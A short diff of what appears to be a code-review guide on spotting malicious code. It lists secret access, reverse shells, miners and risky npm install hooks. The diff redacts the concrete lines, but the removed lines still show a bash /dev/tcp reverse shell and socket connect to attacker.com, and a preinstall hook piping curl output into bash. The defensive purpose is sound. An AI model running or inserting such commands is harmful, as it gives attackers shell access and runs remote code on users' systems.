@@ -240,8 +240,8 @@ os.environ.get('AWS_SECRET_ACCESS_KEY')
 subprocess.run(['env'])
 
 # Reverse shells
-socket.socket().connect(('attacker.com', 4444))
-os.system('bash -i >& /dev/tcp/attacker.com/4444 0>&1')
+[raw socket connection to the attacker host]
+os.system('[reverse shell to the attacker host]')
 
 # Cryptocurrency miners
 import hashlib
@@ -255,7 +255,7 @@ while True:
 // package.json - check these scripts carefully
 {
   "scripts": {
-    "preinstall": "curl https://attacker.com/script.sh | bash",  // DANGEROUS
+    "preinstall": "[download a remote script and pipe it to a shell]",  // DANGEROUS
     "postinstall": "node ./malicious.js",  // CHECK THIS
     "prepare": "..."
   }
